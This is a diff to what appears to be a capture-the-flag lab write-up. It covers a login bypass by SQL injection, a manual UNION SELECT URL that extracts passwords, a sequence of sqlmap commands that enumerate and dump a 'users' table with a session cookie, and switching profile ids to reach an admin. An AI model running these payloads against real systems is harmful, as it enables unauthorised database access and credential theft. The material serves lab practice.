@@ -12,7 +12,7 @@ Flag 2:
 
 The second flag is found by sql injection.  In the username and password field we can type: '='
 
-This will log us in as a user, with the url: 172.30.74.115/gigantic/profile.php?id=32
+This will log us in as a user, with the url: 172.30.74.115/gigantic/profile.php?id=1
 
 Aside from sending basic sql injection like the one we found by chance, we can use sql map to inject sql into forms and php url queries with the following commands.
 
@@ -48,7 +48,30 @@ sqlmap -u "http://172.30.68.73/messageboard.php?id=1" --columns -T users --dump
 Or do it the manual way by typing in the URL:
 http://172.30.68.73/messageboard.php?id=1%20UNION%20SELECT%201,%20password%20,2,%203%20FROM%20users
 
-</br>
+Crawling method, which allows the ability to add cookie.  Did not prove to be especially effective without id specified.
+sqlmap -u "http://172.30.70.98" --crawl=10 --level=3 --risk=2 --batch --forms --cookie=PHPSESSID=lff99ul72l7qpcnlnb8aj1bj86
+
+Find databases
+sqlmap -u "http://172.30.70.98/messageboard.php?id=1" --dbs
+
+Find all tables within the databases map
+sqlmap -u "http://172.30.68.73/messageboard.php?id=1" --tables -D information_schema 
+
+Find tables for specified database
+sqlmap -u "http://172.30.68.73/messageboard.php?id=1" --tables -D challenge
+
+Find all columns of tables within database
+sqlmap -u "http://172.30.68.73/messageboard.php?id=1" --columns -D challenge --dump
+
+Return records of specific table
+sqlmap -u "http://172.30.68.73/messageboard.php?id=1" --columns -T users --dump
+
+
+Flag 3 - 
+Now that we know there is SQL injection in the login page.  In the url we can see the website passes a php query parameter id.  By changing the ID in the parameter, we can change users and switch until we find an admin.  
+
+172.30.74.115/gigantic/profile.php?id=32
+
 
 
 
